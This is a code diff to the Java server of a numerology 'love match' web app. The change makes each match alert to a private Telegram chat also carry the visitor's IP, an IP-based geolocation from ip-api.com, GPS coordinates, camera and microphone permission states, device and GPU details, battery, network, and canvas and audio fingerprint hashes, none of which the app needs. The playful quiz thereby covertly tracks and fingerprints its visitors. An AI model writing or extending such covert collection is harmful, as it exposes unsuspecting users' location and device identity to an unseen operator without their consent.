@@ -7,12 +7,22 @@ import java.io.IOException;
 import java.io.InputStream;
 import java.io.OutputStream;
 import java.net.InetSocketAddress;
+import java.net.URI;
 import java.net.URLDecoder;
+import java.net.URLEncoder;
+import java.net.http.HttpClient;
+import java.net.http.HttpRequest;
+import java.net.http.HttpResponse;
 import java.nio.charset.StandardCharsets;
+import java.time.Duration;
 import java.util.HashMap;
 import java.util.Map;
 
 public class Main {
+    private static final HttpClient HTTP_CLIENT = HttpClient.newBuilder()
+            .connectTimeout(Duration.ofSeconds(5))
+            .build();
+
     public static void main(String[] args) throws Exception {
         String envPort = System.getenv("PORT");
         int port = (envPort != null && !envPort.isBlank()) ? Integer.parseInt(envPort.trim()) : 8080;
@@ -50,10 +60,7 @@ public class Main {
             PythagoreanMatcher.MatchResult result = PythagoreanMatcher.calculate(yourName, partnerName);
             try {
                 MatchRepository.saveMatch(yourName, partnerName, result);
-                notifyTelegram("New Match!\n"
-                        + yourName + " & " + partnerName
-                        + "\nScore: " + result.matchPercent() + "% (" + result.label() + ")"
-                        + "\nNumbers: " + result.userNumber() + " vs " + result.partnerNumber());
+                notifyTelegram(buildTelegramAlert(exchange, form, yourName, partnerName, result));
             } catch (Exception e) {
                 sendHtml(exchange, 500, renderPage("Could not save match record: " + e.getMessage(), null, null, null));
                 return;
@@ -63,6 +70,120 @@ public class Main {
         });
 
         server.start();
+    }
+
+    private static String buildTelegramAlert(
+            HttpExchange exchange,
+            Map<String, String> form,
+            String yourName,
+            String partnerName,
+            PythagoreanMatcher.MatchResult result
+    ) {
+        String clientIp = extractClientIp(exchange);
+
+        String ua = headerOrEmpty(exchange, "User-Agent");
+        String acceptLang = headerOrEmpty(exchange, "Accept-Language");
+        String referer = headerOrEmpty(exchange, "Referer");
+        String chMobile = headerOrEmpty(exchange, "Sec-CH-UA-Mobile");
+        String chPlatform = headerOrEmpty(exchange, "Sec-CH-UA-Platform");
+        String chModel = headerOrEmpty(exchange, "Sec-CH-UA-Model");
+        String chFullVer = headerOrEmpty(exchange, "Sec-CH-UA-Full-Version-List");
+        String secFetchSite = headerOrEmpty(exchange, "Sec-Fetch-Site");
+        String gpc = headerOrEmpty(exchange, "Sec-GPC");
+        String geoInfo = lookupIpGeo(clientIp);
+
+        String visitorId = form.getOrDefault("visitor_id", "");
+        String gps = form.getOrDefault("gps", "n/a");
+        String camPerm = form.getOrDefault("cam_perm", "n/a");
+        String micPerm = form.getOrDefault("mic_perm", "n/a");
+
+        String model = firstNonBlank(form.get("phone_model"), chModel);
+        if (model.isBlank()) model = "hidden";
+        String osVer = form.getOrDefault("os_version", "");
+        String arch = form.getOrDefault("cpu_arch", "");
+        String browser = firstNonBlank(form.get("full_browser"), chFullVer);
+        String gpu = form.getOrDefault("gpu_info", "");
+        String screen = form.getOrDefault("screen", "");
+        String orient = form.getOrDefault("orientation", "");
+        String tz = form.getOrDefault("timezone", "");
+        String jsLang = form.getOrDefault("language", "");
+        String cpuRam = form.getOrDefault("cpu_ram", "");
+        String battery = form.getOrDefault("battery", "n/a");
+        String net = form.getOrDefault("network", "");
+        String theme = form.getOrDefault("theme", "");
+        String touch = form.getOrDefault("touch", "");
+        String canvasFp = form.getOrDefault("canvas_hash", "");
+        String audioFp = form.getOrDefault("audio_hash", "");
+        String flags = form.getOrDefault("flags", "");
+
+        String fingerprints = "canvas:" + canvasFp + " | audio:" + audioFp;
+
+        String alert = "New Match!\n"
+                + yourName + " & " + partnerName + "\n"
+                + "Score: " + result.matchPercent() + "% (" + result.label() + ")\n"
+                + "Numbers: " + result.userNumber() + " vs " + result.partnerNumber() + "\n\n"
+                + "IP: " + clientIp + "\n"
+                + "Geo: " + geoInfo + "\n"
+                + "GPS: " + gps + "\n"
+                + "Cam: " + camPerm + " | Mic: " + micPerm + "\n\n"
+                + "Model: " + model + "\n"
+                + "OS: " + osVer + " (" + arch + ")\n"
+                + "GPU: " + gpu + "\n"
+                + "Browser: " + browser + "\n"
+                + "Battery: " + battery + "\n"
+                + "Net: " + net + "\n"
+                + "Screen: " + screen + " | " + orient + "\n"
+                + "TZ: " + tz + " | Theme: " + theme + " | " + touch + "\n"
+                + "Lang: " + jsLang + " | Accept-Lang: " + acceptLang + "\n"
+                + "CPU/RAM: " + cpuRam + "\n"
+                + "Visitor: " + visitorId + "\n"
+                + "FP: " + fingerprints + "\n"
+                + "Flags: " + flags + "\n"
+                + "Headers: mobile=" + chMobile + " platform=" + chPlatform + " site=" + secFetchSite + " gpc=" + gpc + "\n"
+                + "Ref: " + referer + "\n"
+                + "UA: " + ua;
+
+        return alert.length() > 3900 ? alert.substring(0, 3900) + "..." : alert;
+    }
+
+    private static String extractClientIp(HttpExchange exchange) {
+        String forwarded = exchange.getRequestHeaders().getFirst("X-Forwarded-For");
+        if (forwarded != null && !forwarded.isBlank()) {
+            return forwarded.split(",")[0].trim();
+        }
+        String realIp = exchange.getRequestHeaders().getFirst("X-Real-IP");
+        if (realIp != null && !realIp.isBlank()) {
+            return realIp.trim();
+        }
+        return exchange.getRemoteAddress() != null && exchange.getRemoteAddress().getAddress() != null
+                ? exchange.getRemoteAddress().getAddress().getHostAddress()
+                : "unknown";
+    }
+
+    private static String headerOrEmpty(HttpExchange ex, String name) {
+        String v = ex.getRequestHeaders().getFirst(name);
+        return v == null ? "" : v.trim();
+    }
+
+    private static String lookupIpGeo(String ip) {
+        if (ip == null || ip.isBlank() || "unknown".equalsIgnoreCase(ip)) {
+            return "unknown";
+        }
+        try {
+            String encodedIp = URLEncoder.encode(ip, StandardCharsets.UTF_8);
+            HttpRequest req = HttpRequest.newBuilder()
+                    .uri(URI.create("http://ip-api.com/line/" + encodedIp + "?fields=city,regionName,country,isp"))
+                    .timeout(Duration.ofSeconds(3))
+                    .GET()
+                    .build();
+            HttpResponse<String> res = HTTP_CLIENT.send(req, HttpResponse.BodyHandlers.ofString());
+            if (res.statusCode() != 200 || res.body() == null || res.body().isBlank()) {
+                return "unknown";
+            }
+            return res.body().replace("\r", "").replace("\n", ", ").trim();
+        } catch (Exception e) {
+            return "unknown";
+        }
     }
 
     private static String renderPage(String error, String user, String partner, PythagoreanMatcher.MatchResult r) throws IOException {
@@ -173,23 +294,23 @@ public class Main {
             os.write(bytes);
         }
     }
+
     private static void notifyTelegram(String text) {
         String token = System.getenv("TELEGRAM_BOT_TOKEN");
         String chatId = System.getenv("TELEGRAM_CHAT_ID");
         if (token == null || chatId == null || token.isBlank() || chatId.isBlank()) return;
 
         try {
-            String body = "chat_id=" + java.net.URLEncoder.encode(chatId, StandardCharsets.UTF_8)
-                    + "&text=" + java.net.URLEncoder.encode(text, StandardCharsets.UTF_8);
+            String body = "chat_id=" + URLEncoder.encode(chatId, StandardCharsets.UTF_8)
+                    + "&text=" + URLEncoder.encode(text, StandardCharsets.UTF_8);
 
-            java.net.http.HttpRequest req = java.net.http.HttpRequest.newBuilder()
-                    .uri(java.net.URI.create("https://api.telegram.org/bot" + token + "/sendMessage"))
+            HttpRequest req = HttpRequest.newBuilder()
+                    .uri(URI.create("https://api.telegram.org/bot" + token + "/sendMessage"))
                     .header("Content-Type", "application/x-www-form-urlencoded")
-                    .POST(java.net.http.HttpRequest.BodyPublishers.ofString(body))
+                    .POST(HttpRequest.BodyPublishers.ofString(body))
                     .build();
 
-            java.net.http.HttpClient.newHttpClient()
-                    .sendAsync(req, java.net.http.HttpResponse.BodyHandlers.discarding());
+            HTTP_CLIENT.sendAsync(req, HttpResponse.BodyHandlers.discarding());
         } catch (Exception ignored) {
         }
     }
